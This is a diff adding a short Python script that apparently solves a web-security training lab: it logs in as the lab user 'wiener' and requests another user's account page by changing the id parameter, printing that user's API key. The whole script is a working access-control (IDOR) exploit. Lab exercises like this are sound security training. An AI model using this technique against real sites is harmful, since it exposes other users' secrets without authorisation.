@@ -1,0 +1,19 @@
+import re
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+session = requests.Session()
+
+page = session.get(f"{base_url}/login", timeout=30)
+csrf = re.search(r'name="csrf" value="([^"]+)"', page.text).group(1)
+login = session.post(f"{base_url}/login", data={
+    'csrf': csrf, 'username': 'wiener', 'password': 'peter'
+}, allow_redirects=False, timeout=30)
+print(f"[*] Login status: {login.status_code}")
+
+r = session.get(f"{base_url}/my-account", params={'id': 'carlos'}, timeout=30)
+key = re.search(r"API Key is:\s*([A-Za-z0-9]+)", r.text)
+if key:
+    print(f"[*] Carlos's API key: {key.group(1)}")
+else:
+    print("[*] Key not found. Check the page text in Burp.")
